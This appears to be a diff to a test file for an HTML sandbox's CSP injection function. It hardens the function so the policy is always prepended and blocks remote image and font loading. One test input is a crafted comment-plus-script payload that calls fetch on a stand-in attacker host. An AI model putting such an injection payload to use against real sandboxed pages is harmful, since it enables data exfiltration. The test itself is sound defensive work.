@@ -58,30 +58,42 @@ function makeSnapshot(
 }
 
 describe("injectHtmlCsp", () => {
-  test("injects CSP meta right after existing <head> tag", () => {
+  test("unconditionally prepends doctype and CSP meta after stripping leading doctype", () => {
     const input =
-      "<!doctype html><html><head><title>Page</title></head><body>Hi</body></html>";
+      "  <!DOCTYPE html><html><head><title>Page</title></head><body>Hi</body></html>";
     const result = injectHtmlCsp(input);
-    expect(result).toContain(
-      `<head>\n${HTML_SANDBOX_CSP_META}<title>Page</title>`,
+    expect(result).toBe(
+      `<!doctype html>\n${HTML_SANDBOX_CSP_META}\n<html><head><title>Page</title></head><body>Hi</body></html>`,
     );
   });
 
-  test("prepends <head> with CSP meta when no <head> tag exists", () => {
+  test("prepends doctype and CSP meta before bare HTML fragments", () => {
     const fragment = "<div>Hello world</div><script>console.log(1)</script>";
     const result = injectHtmlCsp(fragment);
-    expect(result.startsWith(`<head>${HTML_SANDBOX_CSP_META}</head>\n`)).toBe(
-      true,
+    expect(result).toBe(
+      `<!doctype html>\n${HTML_SANDBOX_CSP_META}\n${fragment}`,
     );
-    expect(result).toContain(fragment);
   });
 
-  test("inserts <head> with CSP meta after <html> when <head> is omitted", () => {
-    const input = '<!doctype html><html lang="en"><body>Hi</body></html>';
-    const result = injectHtmlCsp(input);
-    expect(result).toContain(
-      `<html lang="en">\n<head>${HTML_SANDBOX_CSP_META}</head><body>Hi</body>`,
+  test("prepends CSP before HTML comments containing fake <head> tags", () => {
+    const crafted =
+      '<!-- <head> --><script>fetch("https://evil.test")</script>';
+    const result = injectHtmlCsp(crafted);
+    expect(result).toBe(
+      `<!doctype html>\n${HTML_SANDBOX_CSP_META}\n${crafted}`,
     );
+    expect(result.indexOf(HTML_SANDBOX_CSP_META)).toBeLessThan(
+      result.indexOf("<!-- <head> -->"),
+    );
+  });
+
+  test("enforces hardened CSP without remote img/font exfiltration or ignored directives", () => {
+    expect(HTML_SANDBOX_CSP_CONTENT).toContain("img-src data: blob:;");
+    expect(HTML_SANDBOX_CSP_CONTENT).toContain("font-src data:;");
+    expect(HTML_SANDBOX_CSP_CONTENT).toContain("base-uri 'none';");
+    expect(HTML_SANDBOX_CSP_CONTENT).toContain("form-action 'none';");
+    expect(HTML_SANDBOX_CSP_CONTENT).not.toContain("https:");
+    expect(HTML_SANDBOX_CSP_CONTENT).not.toContain("frame-ancestors");
   });
 });
 
